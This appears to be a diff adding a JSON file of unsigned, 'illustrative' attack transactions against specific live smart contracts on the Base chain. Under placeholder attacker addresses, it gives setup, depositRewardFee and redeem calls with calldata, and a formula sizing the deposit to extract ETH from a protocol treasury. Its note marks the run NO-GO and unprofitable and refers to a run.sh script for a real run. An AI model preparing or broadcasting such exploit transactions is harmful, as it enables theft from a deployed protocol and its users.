@@ -1,0 +1,36 @@
+{
+  "chain_id": 8453,
+  "pinned_block": 73555784,
+  "note": "Unsigned illustrative txs at Base block 73555784. NO-GO: fresh path is net-negative at live gas; top-ranked account 0xCe70...45e3 is a third-party EOA. Do not broadcast. For a real fresh run, run.sh ACTION=setup/deposit x9/rank/extract computes X at execution time and uses sequential txs; depositRewardFee and redeem are separate txs (not atomic for an EOA).",
+  "transactions": [
+    {
+      "step": "setup_create",
+      "from": "<ATTACKER_ADDRESS>",
+      "to": "0xe68bf377f1F702c92e7104882d73Db7eA94D9b45",
+      "value": "0",
+      "data": "0x663873d8",
+      "estimated_gas": 19737590,
+      "type": "eip1559"
+    },
+    {
+      "step": "extract_depositRewardFee_example",
+      "from": "<RANKED_ATTACKER_ADDRESS>",
+      "to": "0x9b2AE23A9693475f0588E09e814d6977821c1492",
+      "value": "10973182426437",
+      "data": "0xd31c83f2",
+      "estimated_gas": 178385,
+      "type": "eip1559",
+      "note": "X = floor(treasuryETH * totalRankSum / freshScore) at pin for freshScore=4516896; minted ~= 0.9*X*freshScore/T"
+    },
+    {
+      "step": "extract_redeem_example",
+      "from": "<RANKED_ATTACKER_ADDRESS>",
+      "to": "0x9b2AE23A9693475f0588E09e814d6977821c1492",
+      "value": "0",
+      "data": "0xdb006a7500000000000000000000000000000000000000000000000000001ddc1c57ec9c",
+      "estimated_gas": 53544,
+      "type": "eip1559",
+      "note": "minted estimated ~0.9*X*freshScore/T; read actual balance delta before redeem"
+    }
+  ]
+}
